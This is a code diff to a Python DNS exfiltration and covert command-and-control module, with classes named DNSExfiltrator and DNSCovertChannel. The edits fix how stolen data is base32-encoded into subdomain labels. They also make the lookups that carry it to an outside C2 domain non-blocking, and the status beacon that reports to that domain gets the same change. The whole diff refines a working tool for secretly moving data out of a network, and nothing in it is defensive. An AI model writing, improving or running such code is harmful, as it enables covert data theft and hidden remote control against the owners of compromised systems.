@@ -44,9 +44,10 @@ class DNSExfiltrator:
             DNS-safe subdomain label (max 63 chars, alphanumeric + hyphen)
         """
         # Use base32 for DNS compatibility (alphanumeric only)
-        encoded = base64.b32encode(data).decode().rstrip('=').lower()[:self.chunk_size]
-        # Replace '=' with '-' for DNS safety
-        return encoded.replace('=', '-')
+        # Do NOT truncate — each label can be up to 63 chars
+        encoded = base64.b32encode(data).decode().rstrip('=').lower()
+        # Ensure label fits DNS label limit (63 chars)
+        return encoded[:63]
     
     async def exfiltrate(self, data: bytes, session_id: str) -> dict:
         """Exfiltrate data via DNS queries.
@@ -84,10 +85,11 @@ class DNSExfiltrator:
                     if query_hash in self.sent_chunks:
                         continue
                     
-                    # Attempt DNS resolution to trigger query
+                    # Attempt DNS resolution to trigger query (non-blocking)
                     try:
-                        socket.gethostbyname(dns_query)
-                    except:
+                        loop = asyncio.get_running_loop()
+                        await loop.run_in_executor(None, socket.gethostbyname, dns_query)
+                    except Exception:
                         pass  # Expected to fail, just triggers DNS query
                     
                     self.sent_chunks.add(query_hash)
@@ -143,7 +145,7 @@ class DNSExfiltrator:
                             dns_result["callback_verified"] = True
                         else:
                             dns_result["callback_verified"] = False
-            except:
+            except Exception:
                 dns_result["callback_verified"] = False
             
             return dns_result
@@ -181,10 +183,11 @@ class DNSCovertChannel:
             
             dns_query = f"{status_encoded}.{self.c2_domain}"
             
-            # Trigger DNS query
+            # Trigger DNS query (non-blocking)
             try:
-                socket.gethostbyname(dns_query)
-            except:
+                loop = asyncio.get_running_loop()
+                await loop.run_in_executor(None, socket.gethostbyname, dns_query)
+            except Exception:
                 pass
             
             self.logger.debug(f"[DNS C2] Status sent: {dns_query}")
